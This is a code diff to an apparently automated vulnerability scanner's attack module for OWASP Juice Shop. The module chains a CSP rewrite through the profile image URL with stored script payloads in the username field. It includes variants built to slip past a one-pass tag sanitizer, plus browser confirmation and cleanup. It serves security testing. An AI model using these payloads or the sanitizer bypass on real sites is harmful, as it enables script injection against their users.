@@ -316,6 +316,19 @@ class UsernameCspXss(AttackModule):
         "; script-src 'unsafe-inline'",
     ]
     _BENIGN_IMAGE = "/assets/public/images/uploads/default.svg"
+    # Effective payload that must end up stored/rendered. Submitted forms:
+    # plain, plus a one-pass-sanitizer re-formation: a stripper that eats
+    # "<tag" + the next two chars (live Juice Shop's username sanitizer:
+    # "<script>alert" -> "lert", "<b>hello" -> "ello") deletes the
+    # sacrificial "<abc x" and joins "<" + "script>..." back into a live
+    # script tag. Verified live: stored username becomes the effective
+    # payload verbatim.
+    _EFFECTIVE = "<script>window.__zd_xss_hit=1;alert(`xss`)</script>"
+    _USERNAME_VARIANTS = [
+        _EFFECTIVE,
+        "<<abc x" + _EFFECTIVE[1:],
+        "<<script>script>window.__zd_xss_hit=1;alert(`xss`)</script>",
+    ]
 
     def run(self, ctx: AttackContext) -> list[Finding]:
         base = _base(ctx.client)
@@ -323,102 +336,130 @@ class UsernameCspXss(AttackModule):
         # Own throwaway account + cookie auth: the profile page is
         # server-rendered and authenticates by cookie, so Bearer-only
         # reads (or reads under the hunt session's cookie) show a
-        # different user's profile and the rewritten CSP never appears —
-        # the failure mode that hid this flaw.
+        # different user's profile and the rewritten CSP never appears.
         headers, token = _profile_auth(ctx, base)
         if not headers:
             return []
-        username_payload = ("<script>window.__zd_xss_hit=1;"
-                            "alert(`xss`)</script>")
+
+        def profile_page():
+            return ctx.client.get(base + "/profile", headers=headers)
+
+        def csp_of(page):
+            return (page.headers.get("Content-Security-Policy") or "") \
+                if page is not None else ""
+
+        def cleanup():
+            # Restore a benign profile so later modules/other users do
+            # not inherit a weaponized account state.
+            _post_field(ctx, base + "/profile/image/url", "imageUrl",
+                        self._BENIGN_IMAGE, headers)
+            _post_field(ctx, base + "/profile", "username", "zd-cleanup",
+                        headers)
+
         # Negative control: benign image URL must NOT rewrite the CSP.
+        # Storage is verified by readback, never by status: this
+        # endpoint answers 500 on live Juice Shop yet stores the value,
+        # and the old 2xx gate made the module emit nothing at all.
         _post_field(ctx, base + "/profile/image/url", "imageUrl",
-                    self._BENIGN_IMAGE, headers)
-        before = ctx.client.get(base + "/profile", headers=headers)
-        csp_before = (before.headers.get("Content-Security-Policy") or "") \
-            if before is not None else ""
+                    self._BENIGN_IMAGE, headers,
+                    verify=lambda: self._BENIGN_IMAGE in csp_of(profile_page())
+                    or self._BENIGN_IMAGE in (profile_page().text or ""))
+        csp_before = csp_of(profile_page())
         if "unsafe-inline" in csp_before:
+            cleanup()
             return []  # already permissive: no bypass to prove
         lead = None
         for img in self._IMAGE_VARIANTS:
-            r1 = _post_field(ctx, base + "/profile/image/url", "imageUrl",
-                             img, headers)
-            if r1 is None or not (200 <= r1.status_code < 300):
-                continue
-            r2 = _post_field(ctx, base + "/profile", "username",
-                             username_payload, headers)
-            if r2 is None or not (200 <= r2.status_code < 300):
-                continue
-            page = ctx.client.get(base + "/profile", headers=headers)
+            _post_field(
+                ctx, base + "/profile/image/url", "imageUrl", img, headers,
+                verify=lambda: "unsafe-inline" in csp_of(profile_page()))
+            page = profile_page()
             if page is None:
                 continue
-            csp = page.headers.get("Content-Security-Policy") or ""
-            csp_rewritten = ("unsafe-inline" in csp
-                             and "unsafe-inline" not in csp_before)
-            stored_raw = username_payload in (page.text or "")
-            if not csp_rewritten:
-                continue
-            # Browser execution is the confirmation (and triggers any
-            # app-side execution detection on the profile page).
-            browser = getattr(ctx, "browser", None)
-            if browser is not None:
-                from .browser import (_browser_goto, browser_authenticate,
-                                      browser_flag)
-                browser_authenticate(browser, base, token)
-                if _browser_goto(browser, base + "/profile") \
-                        and browser_flag(browser):
-                    return [Finding(
-                        title="CSP bypass via profile image URL — username XSS executed in browser (confirmed)",
-                        severity="high", category="injection",
+            csp = csp_of(page)
+            if "unsafe-inline" not in csp:
+                continue  # image URL did not rewrite the policy
+            for submitted in self._USERNAME_VARIANTS:
+                _post_field(
+                    ctx, base + "/profile", "username", submitted, headers,
+                    verify=lambda: self._EFFECTIVE
+                    in (profile_page().text or ""))
+                page = profile_page()
+                if page is None:
+                    continue
+                csp = csp_of(page)
+                stored_raw = self._EFFECTIVE in (page.text or "")
+                if "unsafe-inline" not in csp or not stored_raw:
+                    continue
+                # Browser execution is the confirmation (and triggers
+                # any app-side execution detection on the profile page).
+                browser = getattr(ctx, "browser", None)
+                if browser is not None:
+                    from .browser import (_browser_goto,
+                                          browser_authenticate,
+                                          browser_flag)
+                    browser_authenticate(browser, base, token)
+                    if _browser_goto(browser, base + "/profile") \
+                            and browser_flag(browser):
+                        finding = Finding(
+                            title="CSP bypass via profile image URL — username XSS executed in browser (confirmed)",
+                            severity="high", category="injection",
+                            endpoint=base + "/profile",
+                            description=(
+                                "The profile page's CSP header is built "
+                                "from the profile image URL. Setting it "
+                                f"to '{img[:60]}' rewrote the policy to "
+                                "allow inline script (baseline: "
+                                f"{csp_before[:80]}; observed: "
+                                f"{csp[:100]}), the username payload "
+                                f"'{submitted[:60]}' was stored as "
+                                f"'{self._EFFECTIVE[:60]}', and it "
+                                "executed in the browser (canary flag "
+                                "set)."),
+                            remediation="Never interpolate user data into CSP headers; encode username on render.",
+                            evidence=Evidence(
+                                method="POST", url=base + "/profile",
+                                status=page.status_code,
+                                request_body=f"imageUrl={img} username={submitted}",
+                                response_headers={
+                                    "Content-Security-Policy": csp},
+                                response_body="canary flag window.__zd_xss_hit set on /profile; CSP rewritten: unsafe-inline present"),
+                            confidence="confirmed",
+                            tags=["csp-bypass", "xss", "header-injection",
+                                  "executed", "a03"])
+                        cleanup()
+                        return [finding]
+                if lead is None:
+                    # Stored payload + rewritten CSP, execution not
+                    # observed: strong lead, not confirmed.
+                    lead = Finding(
+                        title="CSP bypass via profile image URL — policy rewritten and username payload stored raw (execution unverified)",
+                        severity="medium", category="injection",
                         endpoint=base + "/profile",
                         description=(
                             "The profile page's CSP header is built from "
-                            "the profile image URL. Setting it to "
-                            f"'{img[:60]}' rewrote the policy to allow "
-                            f"inline script (observed: {csp[:100]}), and "
-                            "the username script payload executed in the "
-                            "browser (canary flag set)."),
+                            f"the profile image URL: '{img[:60]}' rewrote "
+                            "the policy (baseline had no unsafe-inline; "
+                            f"observed: {csp[:100]}), and the username "
+                            "script payload is served raw on /profile. "
+                            "Execution was not observed in a browser, so "
+                            "this is a lead."),
                         remediation="Never interpolate user data into CSP headers; encode username on render.",
                         evidence=Evidence(
                             method="POST", url=base + "/profile",
                             status=page.status_code,
-                            request_body=f"imageUrl={img} username={username_payload}",
-                            response_headers={"Content-Security-Policy": csp},
-                            response_body="canary flag window.__zd_xss_hit set on /profile; CSP rewritten: unsafe-inline present"),
-                        confidence="confirmed",
+                            request_body=f"imageUrl={img} username={submitted}",
+                            response_headers={
+                                "Content-Security-Policy": csp},
+                            response_body=(page.text or "")[:400]),
+                        confidence="suspected",
                         tags=["csp-bypass", "xss", "header-injection",
-                              "executed", "a03"])]
-            if stored_raw and lead is None:
-                # Stored payload + rewritten CSP, no browser: strong lead,
-                # not confirmed — execution was not observed.
-                lead = Finding(
-                    title="CSP bypass via profile image URL — policy rewritten and username payload stored raw (execution unverified)",
-                    severity="medium", category="injection",
-                    endpoint=base + "/profile",
-                    description=(
-                        "The profile page's CSP header is built from the "
-                        f"profile image URL: '{img[:60]}' rewrote the "
-                        f"policy (baseline had no unsafe-inline; observed: "
-                        f"{csp[:100]}), and the username script payload is "
-                        "served raw on /profile. No browser was available "
-                        "to observe execution, so this is a lead."),
-                    remediation="Never interpolate user data into CSP headers; encode username on render.",
-                    evidence=Evidence(
-                        method="POST", url=base + "/profile",
-                        status=page.status_code,
-                        request_body=f"imageUrl={img} username={username_payload}",
-                        response_headers={"Content-Security-Policy": csp},
-                        response_body=(page.text or "")[:400]),
-                    confidence="suspected",
-                    tags=["csp-bypass", "xss", "header-injection", "a03"])
+                              "a03"])
+                break  # stored + rewritten: no need for more variants
+            if lead is not None:
                 break
-        # Cleanup: restore a benign profile so later modules/other users
-        # do not inherit a weaponized account state.
-        _post_field(ctx, base + "/profile/image/url", "imageUrl",
-                    self._BENIGN_IMAGE, headers)
-        _post_field(ctx, base + "/profile", "username", "zd-cleanup",
-                    headers)
+        cleanup()
         return [lead] if lead is not None else []
-
 
 @register
 class VideoXssSubtitle(AttackModule):
